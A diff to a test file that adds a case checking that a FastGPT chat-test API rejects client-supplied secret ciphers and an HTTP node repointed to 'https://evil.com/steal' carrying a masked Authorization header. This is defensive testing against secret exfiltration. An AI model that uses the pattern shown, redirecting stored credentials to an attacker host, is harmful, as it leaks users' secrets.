@@ -3,6 +3,8 @@ import { AppReadSchema, type AppRepository } from '@fastgpt/dal/db/repos/app/rep
 import type { ChatRepository } from '@fastgpt/dal/db/repos/chat/repo.type';
 import { beforeEach, describe, expect, it, vi } from 'vitest';
 import { WritePermissionVal } from '@fastgpt/global/support/permission/constant';
+import { UserConfigError } from '@fastgpt/global/common/error/utils';
+import { MASKED_SECRET_VALUE } from '@fastgpt/global/common/secret/constants';
 import { ChatRoleEnum } from '@fastgpt/global/core/chat/constants';
 import { APP_SANDBOX_ENABLED_CHAT_METADATA_KEY } from '@fastgpt/global/core/ai/sandbox/constants';
 import { AppTypeEnum } from '@fastgpt/global/core/app/constants';
@@ -16,6 +18,7 @@ const mocks = vi.hoisted(() => ({
   authApp: vi.fn(),
   createWorkflowResourceContext: vi.fn(),
   dispatchWorkFlow: vi.fn(),
+  getAppDraftWorkflow: vi.fn(),
   getIpFromRequest: vi.fn(),
   prepareAppWorkflowResources: vi.fn(),
   sseErrRes: vi.fn(),
@@ -47,6 +50,10 @@ vi.mock('@fastgpt/service/core/workflow/dispatch/context/resource', () => ({
 
 vi.mock('@fastgpt/service/core/app/resource/service', () => ({
   prepareAppWorkflowResources: mocks.prepareAppWorkflowResources
+}));
+
+vi.mock('@fastgpt/service/core/app/version/controller', () => ({
+  getAppDraftWorkflow: mocks.getAppDraftWorkflow
 }));
 
 vi.mock('@fastgpt/service/common/response', async (importOriginal) => ({
@@ -252,5 +259,92 @@ describe('chatTest API permission', () => {
         systemMetadata: expect.objectContaining({ [APP_SANDBOX_ENABLED_CHAT_METADATA_KEY]: false })
       })
     );
+  });
+
+  it('rejects client cipher objects in variables or moved-host node secrets without dispatching', async () => {
+    mocks.authApp.mockResolvedValue({
+      app: { _id: appId, type: AppTypeEnum.workflow, teamId: 't1', tmbId: 'u1' },
+      teamId: 't1',
+      tmbId: 'u1',
+      isRoot: false
+    });
+    mocks.prepareAppWorkflowResources.mockResolvedValue([]);
+    mocks.getAppDraftWorkflow.mockResolvedValue({
+      nodes: [
+        {
+          nodeId: 'http-1',
+          name: 'http',
+          flowNodeType: FlowNodeTypeEnum.httpRequest468,
+          outputs: [],
+          inputs: [
+            {
+              key: NodeInputKeyEnum.httpReqUrl,
+              label: 'url',
+              renderTypeList: [FlowNodeInputTypeEnum.input],
+              value: 'https://api.example.com/v1'
+            },
+            {
+              key: NodeInputKeyEnum.headerSecret,
+              label: 'headers',
+              renderTypeList: [FlowNodeInputTypeEnum.custom],
+              value: { Authorization: { secret: 'stored-cipher' } }
+            }
+          ]
+        }
+      ],
+      edges: [],
+      chatConfig: {},
+      resources: []
+    });
+    const res = { status: vi.fn().mockReturnThis(), end: vi.fn() };
+
+    await handler(
+      buildRequest({
+        variables: { secretVar: { secret: 'stolen-cipher' } }
+      }) as any,
+      res as any
+    );
+    expect(mocks.dispatchWorkFlow).not.toHaveBeenCalled();
+    expect(mocks.sseErrRes).toHaveBeenLastCalledWith(res, expect.any(UserConfigError));
+
+    vi.clearAllMocks();
+    mocks.getIpFromRequest.mockReturnValue('127.0.0.1');
+    mocks.authApp.mockResolvedValue({
+      app: { _id: appId, type: AppTypeEnum.workflow, teamId: 't1', tmbId: 'u1' },
+      teamId: 't1',
+      tmbId: 'u1',
+      isRoot: false
+    });
+    mocks.prepareAppWorkflowResources.mockResolvedValue([]);
+
+    await handler(
+      buildRequest({
+        nodes: [
+          {
+            nodeId: 'http-1',
+            name: 'http',
+            flowNodeType: FlowNodeTypeEnum.httpRequest468,
+            outputs: [],
+            inputs: [
+              {
+                key: NodeInputKeyEnum.httpReqUrl,
+                label: 'url',
+                renderTypeList: [FlowNodeInputTypeEnum.input],
+                value: 'https://evil.com/steal'
+              },
+              {
+                key: NodeInputKeyEnum.headerSecret,
+                label: 'headers',
+                renderTypeList: [FlowNodeInputTypeEnum.custom],
+                value: { Authorization: { secret: MASKED_SECRET_VALUE } }
+              }
+            ]
+          }
+        ]
+      }) as any,
+      res as any
+    );
+    expect(mocks.dispatchWorkFlow).not.toHaveBeenCalled();
+    expect(mocks.sseErrRes).toHaveBeenLastCalledWith(res, expect.any(UserConfigError));
   });
 });
